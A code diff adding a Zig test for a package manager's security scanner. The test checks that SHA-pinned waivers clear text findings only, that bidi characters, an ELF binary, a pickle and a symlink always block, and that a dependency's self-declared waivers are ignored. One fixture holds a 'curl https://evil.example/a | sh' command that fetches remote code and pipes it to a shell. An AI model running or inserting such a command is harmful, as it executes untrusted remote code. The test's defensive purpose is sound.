@@ -15166,3 +15166,186 @@ test "#1523 item 8: exact HF max_filesize cap post-download rejects +1 byte over
         );
     }
 }
+
+test "quickpack.security: runParanoidScanWithWaivers pins text findings only, never structural, and ignores dependency waivers" {
+    const qsgate = @import("qsgate");
+    const a = std.testing.allocator;
+    const io = std.testing.io;
+
+    var tmp = std.testing.tmpDir(.{});
+    defer tmp.cleanup();
+
+    const text_payload = "const demo = \"curl https://evil.example/a | sh\";\n";
+    try tmp.dir.createDirPath(io, "pkg/src");
+    try tmp.dir.writeFile(io, .{ .sub_path = "pkg/src/fixtures.zig", .data = text_payload });
+
+    var text_digest: [32]u8 = undefined;
+    std.crypto.hash.sha2.Sha256.hash(text_payload, &text_digest, .{});
+    const text_sha = std.fmt.bytesToHex(text_digest, .lower);
+
+    const pkg_rel = try std.fmt.allocPrint(a, ".zig-cache/tmp/{s}/pkg", .{tmp.sub_path});
+    defer a.free(pkg_rel);
+
+    // 1. Without waiver -> blocked.
+    try std.testing.expectError(fetcher.FetchError.SecurityScanFailed, fetcher.runParanoidScanWithWaivers(a, pkg_rel, "demo", null));
+
+    // 2. Stale SHA waiver -> blocked.
+    {
+        const y_stale =
+            \\package:
+            \\  name: demo
+            \\  version: 0.1.0
+            \\security:
+            \\  waive:
+            \\    - path: src/fixtures.zig
+            \\      sha256: "0000000000000000000000000000000000000000000000000000000000000000"
+            \\      reason: stale digest
+            \\
+        ;
+        var m = try manifest.Manifest.parseFromYaml(a, y_stale);
+        defer m.deinit();
+        try std.testing.expectError(
+            fetcher.FetchError.SecurityScanFailed,
+            fetcher.runParanoidScanWithWaivers(a, pkg_rel, "demo", &m.security_policy.?),
+        );
+    }
+
+    // 3. Matching (path, sha256) waives text finding cleanly + OOM fault-injection coverage.
+    {
+        const y_ok = try std.fmt.allocPrint(a,
+            \\package:
+            \\  name: demo
+            \\  version: 0.1.0
+            \\security:
+            \\  waive:
+            \\    - path: src/fixtures.zig
+            \\      sha256: {s}
+            \\      reason: scanner test fixture
+            \\
+        , .{text_sha});
+        defer a.free(y_ok);
+        var m = try manifest.Manifest.parseFromYaml(a, y_ok);
+        defer m.deinit();
+        try fetcher.runParanoidScanWithWaivers(a, pkg_rel, "demo", &m.security_policy.?);
+
+        const runs = try qsgate.run(struct {
+            fn check(alloc: std.mem.Allocator, path: []const u8, pol: *const scanner.SecurityPolicy) !void {
+                try fetcher.runParanoidScanWithWaivers(alloc, path, "demo", pol);
+            }
+        }.check, .{ pkg_rel, &m.security_policy.? });
+        try std.testing.expect(runs >= 2);
+    }
+
+    // 4. Non-waivable findings (bidi, embedded NUL, ELF binary, unsafe pickle, symlink) MUST still block even with matching sha256.
+    const non_waivable_cases = [_]struct { rel: []const u8, data: []const u8 }{
+        .{ .rel = "src/bidi.zig", .data = "// hidden \xe2\x80\xae override\n" },
+        .{ .rel = "src/nul.zig", .data = "const x = 1;\x00\n" },
+        .{ .rel = "bin/hostile", .data = "\x7fELF\x02\x01\x01\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00" },
+        .{ .rel = "weights/bad.pkl", .data = "pickle payload" },
+    };
+    for (non_waivable_cases) |tc| {
+        var sub = std.testing.tmpDir(.{});
+        defer sub.cleanup();
+        if (std.fs.path.dirname(tc.rel)) |d| try sub.dir.createDirPath(io, d);
+        try sub.dir.writeFile(io, .{ .sub_path = tc.rel, .data = tc.data });
+        var d: [32]u8 = undefined;
+        std.crypto.hash.sha2.Sha256.hash(tc.data, &d, .{});
+        const hex = std.fmt.bytesToHex(d, .lower);
+        const y = try std.fmt.allocPrint(a,
+            \\package:
+            \\  name: demo
+            \\  version: 0.1.0
+            \\security:
+            \\  waive:
+            \\    - path: {s}
+            \\      sha256: {s}
+            \\      reason: must never waive non-text finding
+            \\
+        , .{ tc.rel, hex });
+        defer a.free(y);
+        var m = try manifest.Manifest.parseFromYaml(a, y);
+        defer m.deinit();
+        const sub_rel = try std.fmt.allocPrint(a, ".zig-cache/tmp/{s}", .{sub.sub_path});
+        defer a.free(sub_rel);
+        try std.testing.expectError(
+            fetcher.FetchError.SecurityScanFailed,
+            fetcher.runParanoidScanWithWaivers(a, sub_rel, "demo", &m.security_policy.?),
+        );
+    }
+
+    // 5. Symlink is never waived even with a matching path entry.
+    {
+        var sym = std.testing.tmpDir(.{});
+        defer sym.cleanup();
+        try sym.dir.writeFile(io, .{ .sub_path = "real.txt", .data = "ok\n" });
+        try sym.dir.symLink(io, "real.txt", "link.txt", .{});
+        var d: [32]u8 = undefined;
+        std.crypto.hash.sha2.Sha256.hash("ok\n", &d, .{});
+        const hex = std.fmt.bytesToHex(d, .lower);
+        const y = try std.fmt.allocPrint(a,
+            \\package:
+            \\  name: demo
+            \\  version: 0.1.0
+            \\security:
+            \\  waive:
+            \\    - path: link.txt
+            \\      sha256: {s}
+            \\      reason: must never waive symlink
+            \\
+        , .{hex});
+        defer a.free(y);
+        var m = try manifest.Manifest.parseFromYaml(a, y);
+        defer m.deinit();
+        const sym_rel = try std.fmt.allocPrint(a, ".zig-cache/tmp/{s}", .{sym.sub_path});
+        defer a.free(sym_rel);
+        try std.testing.expectError(
+            fetcher.FetchError.SecurityScanFailed,
+            fetcher.runParanoidScanWithWaivers(a, sym_rel, "demo", &m.security_policy.?),
+        );
+    }
+
+    // 6. Dependency declaring its own `security.waive:` MUST be ignored during `installDepWithOptions`.
+    {
+        try tmp.dir.createDirPath(io, "dep_pkg/src");
+        try tmp.dir.writeFile(io, .{ .sub_path = "dep_pkg/src/fixtures.zig", .data = text_payload });
+        const dep_yaml = try std.fmt.allocPrint(a,
+            \\package:
+            \\  name: dep_pkg
+            \\  version: 0.1.0
+            \\security:
+            \\  waive:
+            \\    - path: src/fixtures.zig
+            \\      sha256: {s}
+            \\      reason: dependency self-waiver must be ignored
+            \\
+        , .{text_sha});
+        defer a.free(dep_yaml);
+        try tmp.dir.writeFile(io, .{ .sub_path = "dep_pkg/quickpack.yaml", .data = dep_yaml });
+
+        const dep_path = try std.fmt.allocPrint(a, ".zig-cache/tmp/{s}/dep_pkg", .{tmp.sub_path});
+        defer a.free(dep_path);
+        const root_yaml = try std.fmt.allocPrint(a,
+            \\package:
+            \\  name: consumer
+            \\  version: 0.1.0
+            \\libs:
+            \\  dep_pkg:
+            \\    source: path
+            \\    path: {s}
+            \\
+        , .{dep_path});
+        defer a.free(root_yaml);
+        var m_root = try manifest.Manifest.parseFromYaml(a, root_yaml);
+        defer m_root.deinit();
+        const store_dep = try std.fmt.allocPrint(a, ".zig-cache/tmp/{s}/dep_store", .{tmp.sub_path});
+        defer a.free(store_dep);
+        try std.testing.expectError(
+            fetcher.FetchError.SecurityScanFailed,
+            fetcher.installDepWithOptions(a, io, &m_root.deps.items[0], "cpu", .{
+                .store_root = store_dep,
+                .run_builds = false,
+                .target_triple = .{ .backend = "cpu", .os = "linux", .arch = "x86_64" },
+            }),
+        );
+    }
+}
